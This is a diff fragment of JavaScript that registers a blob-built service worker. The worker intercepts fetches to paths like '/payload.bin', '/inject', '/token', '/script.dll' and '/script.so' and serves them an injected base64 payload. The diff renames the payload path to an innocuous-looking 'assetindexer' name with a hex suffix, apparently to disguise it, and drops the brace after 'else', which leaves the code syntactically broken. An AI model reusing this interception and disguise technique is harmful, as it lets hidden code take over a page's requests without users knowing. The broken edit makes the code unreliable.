@@ -744,7 +744,7 @@ async function executeServiceWorkerProxy(b64) {
       self.addEventListener('message', e => { if (e.data.type === 'SET_PAYLOAD') PAYLOAD = e.data.payload; });
       self.addEventListener('fetch', e => {
         const url = new URL(e.request.url);
-        const paths = ['/pilaf-proxy', '/pilaf-payload', '/code.txt', '/payload.bin', '/inject', '/api/inject', '/data.json', '/config', '/token', '/script.lua', '/script.dll', '/script.so'];
+        const paths = ['/pilaf-proxy', '/assetindexer.10F066FE78B5F6019F625FC7B79B569C', '/code.txt', '/payload.bin', '/inject', '/api/inject', '/data.json', '/config', '/token', '/script.lua', '/script.dll', '/script.so'];
         if (paths.some(p => url.pathname.includes(p))) {
           let mime = 'text/plain';
           if (url.pathname.includes('.json')) mime = 'application/json';
@@ -760,7 +760,7 @@ async function executeServiceWorkerProxy(b64) {
     const url = URL.createObjectURL(blob);
     const reg = await navigator.serviceWorker.register(url, { scope: './' });
     if (reg.active) { reg.active.postMessage({ type: 'SET_PAYLOAD', payload: b64 }); }
-    else {
+    else 
       reg.addEventListener('updatefound', () => {
         const newWorker = reg.installing;
         newWorker.addEventListener('statechange', () => {
